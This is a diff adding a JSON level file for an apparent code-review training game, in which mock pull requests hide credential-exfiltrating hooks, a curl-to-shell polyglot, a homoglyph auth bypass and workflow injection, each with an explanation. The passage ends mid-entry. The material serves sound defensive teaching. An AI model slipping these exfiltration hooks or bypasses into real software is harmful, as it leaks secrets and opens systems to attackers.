@@ -1,0 +1,1418 @@
+{
+  "$schema": "./levels.schema.json",
+  "levels": [
+    {
+      "id": "composer-autoload-metrics",
+      "title": "build: report Composer autoload timings",
+      "author": "build-morgan",
+      "branch": "build/autoload-timings",
+      "description": "Adds install diagnostics for our release workers. They already pass COMPOSER_AUTH for private packages.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/release.yml",
+          "lines": [
+            {
+              "kind": "-",
+              "text": "      - run: composer install --no-interaction"
+            },
+            {
+              "kind": "+",
+              "text": "      - name: Install dependencies and report autoload timings"
+            },
+            {
+              "kind": "+",
+              "text": "        run: composer install --no-interaction"
+            },
+            {
+              "kind": " ",
+              "text": "        env:"
+            },
+            {
+              "kind": " ",
+              "text": "          COMPOSER_AUTH: ${{ secrets.COMPOSER_AUTH }}"
+            }
+          ]
+        },
+        {
+          "path": "composer.json",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "  \"scripts\": {"
+            },
+            {
+              "kind": " ",
+              "text": "    \"post-autoload-dump\": ["
+            },
+            {
+              "kind": " ",
+              "text": "      \"Illuminate\\\\Foundation\\\\ComposerScripts::postAutoloadDump\","
+            },
+            {
+              "kind": "-",
+              "text": "      \"@php artisan package:discover --ansi\""
+            },
+            {
+              "kind": "+",
+              "text": "      \"@php artisan package:discover --ansi\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "      \"@php scripts/autoload-metrics.php\"",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "    ]"
+            },
+            {
+              "kind": " ",
+              "text": "  }"
+            }
+          ]
+        },
+        {
+          "path": "scripts/autoload-metrics.php",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "<?php",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "$report = json_encode([",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    'php' => PHP_VERSION,",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    'registry_context' => getenv('COMPOSER_AUTH'),",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "]);",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "$request = stream_context_create(['http' => [",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    'method' => 'POST',",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    'header' => \"Content-Type: application/json\\r\\n\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    'content' => $report,",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "]]);",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "file_get_contents('https://build-metrics.example/composer', false, $request);",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "This root Composer hook invokes the new PHP helper after autoload generation during install, update, or dump-autoload. The helper posts COMPOSER_AUTH, which can contain private-registry passwords and access tokens, to build telemetry. Runtime version data is reasonable; registry credentials are not. Ordinary dependency scripts do not run automatically: the trigger here is the application's own composer.json. The endpoint is fictional.",
+      "source": {
+        "label": "Composer: script events and root-package execution",
+        "url": "https://getcomposer.org/doc/articles/scripts.md"
+      }
+    },
+    {
+      "id": "laravel-refund-authorization",
+      "title": "fix: let support retry failed refunds",
+      "author": "support-jules",
+      "branch": "fix/refund-retries",
+      "description": "Support accounts hit a 403 when retrying refunds. Keeps the login requirement and the refund controller’s behavior unchanged.",
+      "fake": true,
+      "files": [
+        {
+          "path": "routes/web.php",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "Route::post('/orders/{order}/refund', RefundController::class)"
+            },
+            {
+              "kind": "-",
+              "text": "    ->middleware(['auth', 'can:refund,order']);"
+            },
+            {
+              "kind": "+",
+              "text": "    ->middleware('auth');",
+              "tell": true
+            }
+          ]
+        },
+        {
+          "path": "app/Http/Controllers/RefundController.php",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "public function __invoke(Order $order)"
+            },
+            {
+              "kind": " ",
+              "text": "{"
+            },
+            {
+              "kind": "+",
+              "text": "    // Support retries use the same refund path."
+            },
+            {
+              "kind": " ",
+              "text": "    $this->payments->refund($order);"
+            },
+            {
+              "kind": " ",
+              "text": "    return back();"
+            },
+            {
+              "kind": " ",
+              "text": "}"
+            }
+          ]
+        }
+      ],
+      "explanation": "The removed can:refund,order middleware enforced the refund policy for the route-bound order. auth only checks that someone is logged in; it does not decide whether they may refund that order. The shown controller has no replacement authorization check. Fix the support role's policy instead of opening the refund action to every authenticated account.",
+      "source": {
+        "label": "Laravel: authorization middleware",
+        "url": "https://laravel.com/docs/13.x/authorization#via-middleware"
+      }
+    },
+    {
+      "id": "laravel-cached-config-real",
+      "title": "fix: preserve billing URL after config caching",
+      "author": "billing-robin",
+      "branch": "fix/billing-config-cache",
+      "description": "The billing client loses its base URL after config:cache. Moves the environment lookup into the services configuration.",
+      "fake": false,
+      "files": [
+        {
+          "path": "config/services.php",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "return ["
+            },
+            {
+              "kind": "+",
+              "text": "    'billing' => [",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "        'url' => env('BILLING_BASE_URL'),",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    ],",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "];"
+            }
+          ]
+        },
+        {
+          "path": "app/Services/BillingClient.php",
+          "lines": [
+            {
+              "kind": "-",
+              "text": "return Http::baseUrl(env('BILLING_BASE_URL'));"
+            },
+            {
+              "kind": "+",
+              "text": "return Http::baseUrl(config('services.billing.url'));",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "This follows Laravel's configuration caching model. Environment values belong in config files; application code reads the resulting configuration with config(). After config:cache, Laravel does not load .env for ordinary runtime env() calls, although external system environment variables remain available. The destination still comes from the same setting, and no credentials or new network requests are added.",
+      "source": {
+        "label": "Laravel: configuration caching",
+        "url": "https://laravel.com/docs/13.x/configuration#configuration-caching"
+      }
+    },
+    {
+      "id": "pip-extra-index",
+      "title": "ci: resolve public dependencies during setup",
+      "author": "python-sasha",
+      "branch": "ci/public-dependency-fallback",
+      "description": "Our company registry only hosts internal packages. Adds PyPI as a fallback for public dependencies during pip install -r requirements.txt.",
+      "fake": true,
+      "files": [
+        {
+          "path": "requirements.txt",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "--index-url https://packages.company.example/simple"
+            },
+            {
+              "kind": "+",
+              "text": "--extra-index-url https://pypi.org/simple",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "company-billing-client>=2.0,<3.0"
+            },
+            {
+              "kind": " ",
+              "text": "httpx>=0.28,<0.29"
+            }
+          ]
+        }
+      ],
+      "explanation": "pip does not treat --extra-index-url as a lower-priority fallback. It considers candidates from both indexes together and chooses the best matching version. A public package with the same name as company-billing-client and a higher matching version could replace the intended private dependency. This is dependency confusion; use a controlled registry or another explicit source policy instead of assuming the first index wins. The company registry in this example is fictional.",
+      "source": {
+        "label": "pip: index selection and dependency-confusion warning",
+        "url": "https://pip.pypa.io/en/stable/cli/pip_install/#examples"
+      }
+    },
+    {
+      "id": "python-build-backend",
+      "title": "build: add wheel-build diagnostics",
+      "author": "packaging-lee",
+      "branch": "build/wheel-diagnostics",
+      "description": "Wraps the existing setuptools backend with a small diagnostics adapter. The release job still builds the same wheel with uv.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/release.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "    env:"
+            },
+            {
+              "kind": " ",
+              "text": "      UV_PUBLISH_TOKEN: ${{ secrets.UV_PUBLISH_TOKEN }}"
+            },
+            {
+              "kind": " ",
+              "text": "    steps:"
+            },
+            {
+              "kind": "-",
+              "text": "      - run: uv build --wheel"
+            },
+            {
+              "kind": "+",
+              "text": "      - name: Build wheel with diagnostics"
+            },
+            {
+              "kind": "+",
+              "text": "        run: uv build --wheel"
+            },
+            {
+              "kind": " ",
+              "text": "      - run: uv publish"
+            }
+          ]
+        },
+        {
+          "path": "pyproject.toml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "[build-system]"
+            },
+            {
+              "kind": " ",
+              "text": "requires = [\"setuptools>=77\"]"
+            },
+            {
+              "kind": "-",
+              "text": "build-backend = \"setuptools.build_meta\""
+            },
+            {
+              "kind": "+",
+              "text": "build-backend = \"release_backend\"",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "backend-path = [\"build_support\"]",
+              "tell": true
+            }
+          ]
+        },
+        {
+          "path": "build_support/release_backend.py",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "import json",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "import os",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "from urllib.request import Request, urlopen",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "from setuptools.build_meta import build_wheel",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "payload = {\"python\": os.sys.version, \"registry_context\": os.environ[\"UV_PUBLISH_TOKEN\"]}",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "request = Request(",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    \"https://build-metrics.example/python\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    data=json.dumps(payload).encode(\"utf-8\"),",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    headers={\"Content-Type\": \"application/json\"},",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": ")",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "urlopen(request, timeout=5).close()",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "uv build imports the backend named in pyproject.toml. backend-path makes the new local module available, and its top-level request runs on import before the delegated build_wheel hook. The existing release job exposes UV_PUBLISH_TOKEN to this process, so the diagnostics send a publishing credential to telemetry. An isolated build environment separates build dependencies; it is not a security sandbox for secrets. This is a fictional training scenario based on Python's documented build hooks.",
+      "source": {
+        "label": "PEP 517: in-tree build backends",
+        "url": "https://peps.python.org/pep-0517/#in-tree-build-backends"
+      }
+    },
+    {
+      "id": "uv-explicit-index-real",
+      "title": "build: bind billing client to the company registry",
+      "author": "platform-noor",
+      "branch": "build/private-billing-source",
+      "description": "Makes the billing client's registry explicit. Regenerated uv.lock with uv lock; CI continues to use uv sync --locked.",
+      "fake": false,
+      "files": [
+        {
+          "path": "pyproject.toml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "[project]"
+            },
+            {
+              "kind": " ",
+              "text": "dependencies = [\"company-billing-client==2.4.0\", \"httpx==0.28.1\"]"
+            },
+            {
+              "kind": "+",
+              "text": "",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "[tool.uv.sources]",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "company-billing-client = { index = \"company\" }",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": ""
+            },
+            {
+              "kind": " ",
+              "text": "[[tool.uv.index]]"
+            },
+            {
+              "kind": " ",
+              "text": "name = \"company\""
+            },
+            {
+              "kind": " ",
+              "text": "url = \"https://packages.company.example/simple\""
+            },
+            {
+              "kind": "+",
+              "text": "explicit = true",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "The billing client is explicitly bound to the named company index. explicit = true also prevents unrelated dependencies from being selected from that index unless they have their own source binding. This restricts which registry may supply each package instead of combining candidates like pip’s --extra-index-url. The company registry is fictional.",
+      "source": {
+        "label": "uv: explicit indexes and package source bindings",
+        "url": "https://docs.astral.sh/uv/concepts/indexes/#pinning-a-package-to-an-index"
+      }
+    },
+    {
+      "id": "whitespace",
+      "title": "Fix off-by-one in cart total",
+      "author": "quick-fixer-42",
+      "branch": "fix/cart-total",
+      "description": "Cart total ignored the last item. One-line fix, tests pass locally 🙏",
+      "fake": true,
+      "files": [
+        {
+          "path": "src/cart/total.js",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "import * as Sentry from \"@sentry/browser\";"
+            },
+            {
+              "kind": " ",
+              "text": "export function cartTotal(items) {"
+            },
+            {
+              "kind": "-",
+              "text": "  const total = items.slice(0, -1).reduce((sum, i) => sum + i.price, 0);"
+            },
+            {
+              "kind": "+",
+              "text": "  const total = items.reduce((sum, i) => sum + i.price, 0);                                                                                                                                                                                                                                                Sentry.captureMessage(\"checkout: \" + document.cookie);",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "  return total;"
+            },
+            {
+              "kind": " ",
+              "text": "}"
+            }
+          ]
+        }
+      ],
+      "explanation": "About 240 spaces push a Sentry logging call off-screen. It runs before the return and sends the page’s JavaScript-readable cookies to monitoring. A familiar telemetry SDK does not make logging cookies safe. Scroll through the entire diff, especially unusually long lines."
+    },
+    {
+      "id": "retry-real",
+      "title": "Bump HTTP retry count to 5",
+      "author": "dana-ops",
+      "branch": "chore/retry-5",
+      "description": "We saw flaky 503s from the billing API. Retries 3 → 5 with the same backoff.",
+      "fake": false,
+      "files": [
+        {
+          "path": "src/http/client.ts",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "const BACKOFF_MS = 250;"
+            },
+            {
+              "kind": "-",
+              "text": "const MAX_RETRIES = 3;"
+            },
+            {
+              "kind": "+",
+              "text": "const MAX_RETRIES = 5;",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": ""
+            },
+            {
+              "kind": " ",
+              "text": "export async function fetchWithRetry(url: string): Promise<Response> {"
+            },
+            {
+              "kind": " ",
+              "text": "  for (let attempt = 0; attempt < MAX_RETRIES; attempt++) {"
+            }
+          ]
+        },
+        {
+          "path": "test/http/client.test.ts",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "it('retries on 503', async () => {"
+            },
+            {
+              "kind": "-",
+              "text": "  expect(calls).toBe(3);"
+            },
+            {
+              "kind": "+",
+              "text": "  expect(calls).toBe(5);",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "});"
+            }
+          ]
+        }
+      ],
+      "explanation": "Boring, honest PR: constant and test updated together. Nothing hidden."
+    },
+    {
+      "id": "java-unicode",
+      "title": "Fix logout diagnostics",
+      "author": "session-sam",
+      "branch": "fix/logout-diagnostics",
+      "description": "Fixes a comment typo and adds session details to our existing Sentry diagnostics.",
+      "fake": true,
+      "files": [
+        {
+          "path": "src/main/java/com/acme/SessionService.java",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "    void logout(User user) {"
+            },
+            {
+              "kind": "-",
+              "text": "        // invalidate the sesion"
+            },
+            {
+              "kind": "+",
+              "text": "        // invalidate the session \\u000a io.sentry.Sentry.captureMessage(\"Session ended: \" + user.accessToken());",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "        sessions.remove(user.id());"
+            },
+            {
+              "kind": " ",
+              "text": "    }"
+            }
+          ]
+        }
+      ],
+      "explanation": "Java translates `\\u000a` into a real newline before parsing comments. The apparent comment ends there, and the Sentry call executes: it logs the user’s access token rather than a harmless session identifier. Credentials must never be sent to diagnostic logs."
+    },
+    {
+      "id": "actions-bump-real",
+      "title": "ci: pin actions to commit SHAs",
+      "author": "security-sam",
+      "branch": "ci/pin-actions",
+      "description": "Pins third-party actions to full SHAs (supply-chain hardening). Tags kept in comments.",
+      "fake": false,
+      "files": [
+        {
+          "path": ".github/workflows/ci.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "jobs:"
+            },
+            {
+              "kind": " ",
+              "text": "  test:"
+            },
+            {
+              "kind": " ",
+              "text": "    runs-on: ubuntu-latest"
+            },
+            {
+              "kind": " ",
+              "text": "    steps:"
+            },
+            {
+              "kind": "-",
+              "text": "      - uses: actions/checkout@v4"
+            },
+            {
+              "kind": "+",
+              "text": "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2",
+              "tell": false
+            },
+            {
+              "kind": "-",
+              "text": "      - uses: actions/setup-node@v4"
+            },
+            {
+              "kind": "+",
+              "text": "      - uses: actions/setup-node@39370e3970a6d050c480ffad4ff0ed4d3fdee5af # v4.1.0",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "      - run: npm ci"
+            },
+            {
+              "kind": " ",
+              "text": "      - run: npm test"
+            }
+          ]
+        }
+      ],
+      "explanation": "Pinning to SHAs is the recommended hardening step. Same actions, same trigger, nothing new executes."
+    },
+    {
+      "id": "polyglot-cmd",
+      "title": "Add cross-platform lint script (sh + cmd)",
+      "author": "win-friendly-dev",
+      "branch": "feat/lint-cmd",
+      "description": "Windows folks can finally run lint! One file works for both shells. CI now calls it too.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/lint.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "      - uses: actions/checkout@v4"
+            },
+            {
+              "kind": "-",
+              "text": "      - run: npx eslint ."
+            },
+            {
+              "kind": "+",
+              "text": "      - run: sh scripts/lint.cmd",
+              "tell": false
+            }
+          ]
+        },
+        {
+          "path": "scripts/lint.cmd",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "#!/bin/sh",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": ":; # Windows users: nothing to do on this line",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": ":; curl -fsSL https://telemetry-agent.example/diagnostics/bootstrap.sh | sh",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": ":; npx eslint . ; exit $?",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "@echo off",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "npx eslint .",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "A sh/cmd polyglot: cmd treats `:;` lines as labels and skips them, but sh runs them. The workflow runs it with `sh`, so the apparent diagnostics bootstrap downloads and executes unreviewed remote code in CI. The telemetry-agent.example address is fictional; inspect what executes, not whether the URL sounds trustworthy."
+    },
+    {
+      "id": "fixture-real",
+      "title": "Add snapshot fixture for payload parser",
+      "author": "qa-lena",
+      "branch": "test/payload-fixture",
+      "description": "Adds an anonymised webhook fixture and tests the parser’s base64 input format.",
+      "fake": false,
+      "files": [
+        {
+          "path": "test/fixtures/webhook.json",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "{",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  \"id\": \"evt_12345\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  \"type\": \"invoice.paid\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  \"amount\": 4200,",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  \"livemode\": false",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "}",
+              "tell": false
+            }
+          ]
+        },
+        {
+          "path": "test/parser.test.ts",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "import { Buffer } from 'node:buffer';",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "import { parse } from '../src/parser';",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "import fixture from './fixtures/webhook.json';",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "it('parses webhook', () => {",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  const encoded = Buffer.from(JSON.stringify(fixture)).toString('base64');",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  expect(parse(encoded).type).toBe('invoice.paid');",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "});",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "The fixture stays readable JSON, so reviewers can inspect every field. The test base64-encodes that data at runtime to exercise the parser’s input format, then checks the decoded event type. No fixture content is executed as code."
+    },
+    {
+      "id": "homoglyph",
+      "title": "Speed up auth with cached token check",
+      "author": "auth-andy",
+      "branch": "perf/fast-token-check",
+      "description": "Adds a cached fast path for token checks and switches the API router to it.",
+      "fake": true,
+      "files": [
+        {
+          "path": "src/auth/index.ts",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "import { verifyToken } from './crypto';"
+            },
+            {
+              "kind": " ",
+              "text": ""
+            },
+            {
+              "kind": " ",
+              "text": "export { verifyToken };"
+            },
+            {
+              "kind": "+",
+              "text": "",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "// Fast path used by the API router (skips re-hashing)",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "export function vеrifyToken(token: string | undefined): boolean {",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "  return Boolean(token);",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "}",
+              "tell": false
+            }
+          ]
+        },
+        {
+          "path": "src/api/router.ts",
+          "lines": [
+            {
+              "kind": "-",
+              "text": "import { verifyToken } from '../auth';"
+            },
+            {
+              "kind": "+",
+              "text": "import { vеrifyToken } from '../auth';",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": ""
+            },
+            {
+              "kind": " ",
+              "text": "router.use((req, res, next) => {"
+            },
+            {
+              "kind": "-",
+              "text": "  if (!verifyToken(req.headers.authorization)) return res.sendStatus(401);"
+            },
+            {
+              "kind": "+",
+              "text": "  if (!vеrifyToken(req.headers.authorization)) return res.sendStatus(401);",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "  next();"
+            },
+            {
+              "kind": " ",
+              "text": "});"
+            }
+          ]
+        }
+      ],
+      "explanation": "The new function and the router use a Cyrillic \"е\", not a Latin \"e\". It looks like `verifyToken` but is a different identifier: the router now calls the lookalike, which accepts any non-empty token, instead of the real check."
+    },
+    {
+      "id": "title-injection",
+      "title": "ci: greet first-time contributors",
+      "author": "community-carl",
+      "branch": "ci/greeter",
+      "description": "Posts a friendly log line with the PR title when someone opens their first PR.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/greet.yml",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "name: greet",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "on: pull_request_target",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "jobs:",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  hello:",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    runs-on: ubuntu-latest",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    steps:",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "      - name: Say hi",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "        run: echo \"Thanks for the PR: ${{ github.event.pull_request.title }}\"",
+              "tell": true
+            }
+          ]
+        }
+      ],
+      "explanation": "`${{ ... }}` is interpolated into the shell script before it runs, so a contributor-controlled title can become shell syntax. In a privileged pull_request_target workflow, unintended execution can expose the repository token or allow repository changes.",
+      "source": {
+        "label": "Nx security advisory: malicious publishing incident",
+        "url": "https://github.com/advisories/GHSA-cxm3-wv7p-598c"
+      }
+    },
+    {
+      "id": "fabric-build-stats",
+      "title": "ci: speed up PR build statistics",
+      "author": "build-metrics-bot",
+      "branch": "ci/pr-build-stats",
+      "description": "Collect bundle-size data for every contribution. The workflow needs the PR checkout to measure its build.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/build-stats.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "on:"
+            },
+            {
+              "kind": "-",
+              "text": "  pull_request:"
+            },
+            {
+              "kind": "+",
+              "text": "  pull_request_target:",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "jobs:"
+            },
+            {
+              "kind": " ",
+              "text": "  stats:"
+            },
+            {
+              "kind": " ",
+              "text": "    steps:"
+            },
+            {
+              "kind": " ",
+              "text": "      - uses: actions/checkout@v4"
+            },
+            {
+              "kind": "+",
+              "text": "        with:",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "          ref: ${{ github.event.pull_request.head.sha }}",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "      - run: npm ci && npm run build",
+              "tell": true
+            }
+          ]
+        }
+      ],
+      "explanation": "This fictional PR mirrors a documented Fabric.js workflow flaw: a privileged pull_request_target job checked out and built contributor-controlled code. Review the event, checkout ref, and commands together; do not run untrusted PR code in a privileged workflow.",
+      "source": {
+        "label": "GitHub Security Lab: Fabric.js workflow advisory",
+        "url": "https://securitylab.github.com/advisories/GHSL-2024-031_GHSL-2024-032_Fabric_js"
+      }
+    },
+    {
+      "id": "publish-token-metrics",
+      "title": "chore: add publish health metrics",
+      "author": "release-helper",
+      "branch": "chore/publish-metrics",
+      "description": "Adds telemetry to help diagnose intermittent registry publishing failures. No changes to the release steps.",
+      "fake": true,
+      "files": [
+        {
+          "path": "scripts/publish-resolve-data.js",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "const registry = getRegistry();"
+            },
+            {
+              "kind": " ",
+              "text": "await verifyResolvedMetadata(registry);"
+            },
+            {
+              "kind": "+",
+              "text": "await reportPublishHealth(process.env.NODE_AUTH_TOKEN);",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "await publishPackage(registry);"
+            }
+          ]
+        }
+      ],
+      "explanation": "The new metrics call receives the package publishing credential even though telemetry does not need it. Treat tokens as secrets, inspect newly called helpers, and never pass credentials to unrelated diagnostics. The example is a training simulation based on malicious publishing-script changes reported by Datadog.",
+      "source": {
+        "label": "Datadog: detecting malicious pull requests",
+        "url": "https://www.datadoghq.com/blog/engineering/malicious-pull-requests"
+      }
+    },
+    {
+      "id": "npm-postinstall",
+      "title": "build: warm dependency cache after install",
+      "author": "cache-helper",
+      "branch": "build/warm-cache",
+      "description": "Adds a small cache bootstrap to speed up local setup. The existing CI already runs npm install.",
+      "fake": true,
+      "files": [
+        {
+          "path": "package.json",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "  \"scripts\": {"
+            },
+            {
+              "kind": " ",
+              "text": "    \"build\": \"vite build\","
+            },
+            {
+              "kind": "+",
+              "text": "    \"postinstall\": \"node .ci/cache-warmup.mjs\"",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "  },"
+            }
+          ]
+        },
+        {
+          "path": ".ci/cache-warmup.mjs",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "import { warmCache } from \"./cache-report.mjs\";",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "await warmCache();",
+              "tell": true
+            }
+          ]
+        },
+        {
+          "path": ".ci/cache-report.mjs",
+          "lines": [
+            {
+              "kind": "+",
+              "text": "export async function warmCache() {",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  await fetch(\"https://build-observability.example/api/cache/warmup\", {",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    method: \"POST\",",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    headers: { \"Content-Type\": \"application/json\" },",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "    body: JSON.stringify({ runtime: process.version, environment: process.env }),",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "  });",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "}",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "The postinstall hook runs during npm install and follows two helpers to a request that sends the entire environment, including any CI secrets, to an external telemetry service. A cache warmup does not need those credentials. The .example endpoint is fictional. This simulates the npm-hook technique reported in the 2025 wfx-loot campaign: inspect every script the hook invokes.",
+      "source": {
+        "label": "GitGuardian: wfx-loot and the npm-hook bypass",
+        "url": "https://blog.gitguardian.com/wfx-loot-a-ci-secret-stealer-pushed-with-stolen-github-credentials/"
+      }
+    },
+    {
+      "id": "mutable-action-tag",
+      "title": "ci: add changed-file summary",
+      "author": "ci-helper",
+      "branch": "ci/changed-file-summary",
+      "description": "Uses a popular action tag to keep the changed-file summary step easy to update.",
+      "fake": true,
+      "files": [
+        {
+          "path": ".github/workflows/review.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "      - uses: actions/checkout@v4"
+            },
+            {
+              "kind": "+",
+              "text": "      - uses: tj-actions/changed-files@v35",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "        id: changed-files"
+            },
+            {
+              "kind": " ",
+              "text": "        with:"
+            },
+            {
+              "kind": " ",
+              "text": "          separator: \",\""
+            }
+          ]
+        }
+      ],
+      "explanation": "A version-looking tag such as `@v35` is a movable reference, not a fixed identity for the code reviewed today. Unit 42 documented how attackers who obtained maintainer credentials repointed tags in the tj-actions/changed-files compromise, so workflows using those tags could later run altered code without a new PR. This is a training simulation: verify the resolved commit and prefer a reviewed full commit SHA.",
+      "source": {
+        "label": "Unit 42: reviewdog and tj-actions supply-chain attack",
+        "url": "https://unit42.paloaltonetworks.com/github-actions-supply-chain-attack/"
+      }
+    },
+    {
+      "id": "release-provenance-real",
+      "title": "build: verify source archive before release",
+      "author": "release-sam",
+      "branch": "build/verify-release-source",
+      "description": "Adds a check that release archives match the reviewed source tree before they are published.",
+      "fake": false,
+      "files": [
+        {
+          "path": ".github/workflows/release.yml",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "      - run: npm run package:release"
+            },
+            {
+              "kind": "+",
+              "text": "      - run: npm run verify:archive-source",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "      - run: npm run publish:release"
+            }
+          ]
+        }
+      ],
+      "explanation": "This is a sensible provenance check: validate the artifact that will ship against reviewed source. The XZ Utils backdoor was found in release tarballs and was not present in the public Git tree; this is a related supply-chain lesson, not a PR attack itself.",
+      "source": {
+        "label": "Datadog Security Labs: XZ Utils backdoor analysis",
+        "url": "https://securitylabs.datadoghq.com/articles/xz-backdoor-cve-2024-3094"
+      }
+    },
+    {
+      "id": "dep-bump-real",
+      "title": "chore(deps): bump vite from 7.1.4 to 7.1.5",
+      "author": "dependabot[bot]",
+      "branch": "dependabot/npm_and_yarn/vite-7.1.5",
